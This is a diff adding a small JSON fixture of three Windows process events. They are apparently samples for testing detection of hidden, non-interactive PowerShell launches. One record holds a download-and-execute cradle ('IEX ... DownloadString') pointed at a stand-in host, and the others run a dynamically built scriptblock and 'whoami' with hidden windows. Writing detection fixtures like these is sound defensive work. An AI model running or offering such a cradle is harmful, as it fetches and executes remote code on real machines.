@@ -1,0 +1,5 @@
+[
+  {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -noni -c \"IEX (New-Object Net.WebClient).DownloadString('http://x/a')\""},
+  {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "\"powershell.exe\" -noni -nop -w hidden -c &([scriptblock]::create($s))"},
+  {"Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe", "CommandLine": "pwsh.exe /NoProfile /WindowStyle Hidden /NonInteractive -c whoami"}
+]
